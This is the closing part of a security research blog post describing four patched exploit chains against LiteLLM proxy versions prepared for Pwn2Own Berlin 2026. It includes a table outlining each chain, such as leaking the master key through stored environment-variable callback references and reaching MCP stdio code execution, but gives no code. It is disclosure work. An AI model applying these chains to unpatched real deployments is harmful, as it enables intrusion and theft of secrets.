+The problem was scope. `df75e79615` protected the immediate path (resolving callback params during inference request pre-call). `/key/generate` is a storage path (writing metadata to DB). Two entirely different code paths — only one was fixed.
+
+The deeper issue: env-ref resolution wasn’t a centralized operation — it was scattered across the codebase. Anywhere that accepted a user-supplied string and eventually passed it to `get_secret()` or `os.environ[...]` was potentially vulnerable. The fix needed to happen at write time, not by patching one resolution path.
+
+#### Result
+
+We were able to develop our fourth and final root RCE exploit for LiteLLM v1.83.14 ahead of the Pwn2Own contest. However, BerriAI quickly patched the vulnerability, as they always do: commit f2f1e3a0ba introduced `validate_no_callback_env_reference` to `AddTeamCallback.validate_callback_vars` (`_types.py:1870`), which rejects environment variable references during Pydantic validation before they can ever reach the database.
+
+Around the same time we discovered our bug had been patched, we also learned that our LiteLLM entry wasn’t successfully registered due to submission limits and a high volume of participants. So, our journey ends here – or at least this is what we thought.
+
+#### One Final Surprise
+
+After Pwn2Own concluded, we discovered that the specific version of LiteLLM used in the contest was actually v1.83.14-stable.patch.3. Surprisingly, this version did not include the f2f1e3a0ba patch. In fact, our original exploit for v1.83.14 could still leak the master key without any issues.
+
+The only hurdle was a separate commit that blocked our original RCE method via the MCP server by requiring either a cookie or authorization header for MCP server creation. This wasn’t a issue for us though: since we could still leak the master key, all we needed to do was log into the WebUI, grab the cookie, and the rest was smooth sailing.
+
+Ultimately, we developed one final exploit tailored specifically for LiteLLM `v1.83.14-stable.patch.3` – the exact version running at Pwn2Own Berlin 2026. Had our registration gone through, we would have another successful entry at the contest.
+
+![](https://starlabs.sg/blog/2026/images/Race%20Against%20The%20Patch%20-%20The%20Evolution%20of%20Four%20Exploit%20Chains%20in%20LiteLLM-002.png)
+
+While it’s unfortunate we couldn’t compete, we still want to share and demonstrate our final result:
+
+(The LiteLLM docker image we used for demo is `docker.litellm.ai/berriai/litellm:main-v1.83.14-stable.patch.3`)
+
+## The Race, At a Glance
+
+Below is a table summarizing our race against BerriAI, the development team behind LiteLLM:
+
+| Version | Released | Attacker start | Chain (primitives → sink) | Killed by | Window |
+| --- | --- | --- | --- | --- | --- |
+| 1.82.3-stable | Mar 17 | Unauthenticated | DB pool exhaustion → auth-bypass-on-DB-down (admin identity) → Jinja2 SSTI or guardrail sandbox escape | SSTI fix `d910a95`; sandbox went public (X41 D-Sec); ZDI disallowed `allow_requests_on_db_unavailable` | — |
+| 1.83.0-nightly | Mar 31 | - | - | - | ~14 days |
+| 1.83.3-stable | Apr 14 | - | - | - | ~14 days |
+| 1.83.7-stable | Apr 19 | `internal_user` key | Premium-gate bypass via `metadata` → prefix-match route gate → `/user/update` role escalation → MCP stdio RCE | `/user/update` field guard `e6f18ce` | ~5 days* |
+| 1.83.10-stable | Apr 28 | `internal_user` key | (same gate bypass) → unauth `/onboarding/get_token` leaks invitee key → team-admin can invite a `proxy_admin` → MCP stdio RCE | onboarding session verification, PR #26843 | ~9 days |
+| 1.83.14-stable | May 2 | `internal_user` key | Stored `os.environ/LITELLM_MASTER_KEY` callback ref → Langfuse passthrough exfils master key → MCP stdio RCE | write-time env-ref rejection `f2f1e3a` | ~4 days |
+| 1.83.14-stable.patch.3 | May 8 (P2O build) | `internal_user` key | Same master-key leak — `f2f1e3a` not present in this build; MCP gated by cookie, so leak master key → log into WebUI → grab cookie → MCP stdio RCE | — (the version actually run at the contest) | ~6 days** |
+
+- * : After v1.82.3, we resume our research after the release of v1.83.7.
+- ** : We finished the exploit after Pwn2Own.
+
+Why were the patches so fast? A few things probably stacked up.
+
+First, the pipeline. After a supply-chain attack on LiteLLM’s PyPI packages in March 2026, BerriAI rebuilt their release setup (the new “CI/CD v2”: isolated builds, stronger gates, signed images).
+
+Second, the timing. The weeks we were working in were full of auth, MCP, onboarding, and callback changes. Many on the exact surfaces that we use for our chains. By the time v1.84.0 shipped, the team described this stretch as work that “shipped in tight sequence.” It looks like a hardening push before Pwn2Own.
+
+Third, we weren’t the only ones. The same period saw other reports come in
+
+- CVE-2026-30623,
+- CVE-2026-42208,
+
+and the X41 advisory that killed our Bug 3. That alone speeds up patching and it explains why some fixes landed on bugs we found.
+
+## Conclusion
+
+This research started as Pwn2Own preparation, but quickly became a race against a target that kept moving under our feet.
+
+Across four LiteLLM versions, the goal never changed: start from the attacker position allowed by the contest rules and end with code execution inside the proxy container. What changed was everything in between. v1.82.3 gave us a pre-auth path under a specific failure mode. v1.83.7 turned into a metadata and authorization-boundary problem. v1.83.10 forced us through invitation and onboarding logic after direct role escalation was patched. v1.83.14 removed the obvious admin-escalation paths, so we stopped trying to become admin and went after the master key instead.
+
+The main lesson is that none of these chains came from a single spectacular bug. Most of the individual issues looked like small primitives: a field accepted in metadata, a route check using prefix matching, a self-update path missing field-level authorization, an unauthenticated onboarding helper, or a stored callback value later resolved as a secret. The impact came from composition. In a gateway like LiteLLM, features that look separate on paper — auth, routing, billing, callbacks, integrations, secret handling, and admin tooling — often meet at the same trust boundary.
+
+LLM-assisted auditing helped us move faster, and it was genuinely useful for finding suspicious code paths and individual vulnerabilities. But it did not replace the actual exploit-chain thinking. Once we had a post-auth RCE sink, the hard part was reasoning backward from the contest-allowed attacker position, identifying the missing capability, and looking for a privilege-boundary bypass. The LLM could help summarize unfamiliar code paths, enumerate routes, compare patches, and trace user-controlled data toward dangerous sinks, but the chain still came from manual threat modeling and validation.
+
+In the end, we did not get to bring these chains to the Pwn2Own stage. But the race itself was worth documenting. It showed both the strength and the limit of LLM-assisted vulnerability research: LLMs can help find bugs and speed up code auditing, but turning scattered primitives into a reliable full-chain exploit still requires human reasoning.
+
+## References
+
+- https://www.x41-dsec.de/lab/advisories/x41-2026-001-litellm/
+- fix(auth): centralize common_checks to close authorization bypass"
+- fix(proxy): improve input validation on management endpoints"
+- fix(guardrails): replace custom_code sandbox with RestrictedPython"
+- fix: align field-level checks in user and key update endpoints"
+- chore(auth): harden invite-link onboarding token flow
+- chore(proxy): block env callback refs in key metadata
+
+On this page
+
+- info@starlabs.sg
+- No.2 Boon Leat Terrace
+- #05-02 Harbourside Building 2
+- Singapore 119844
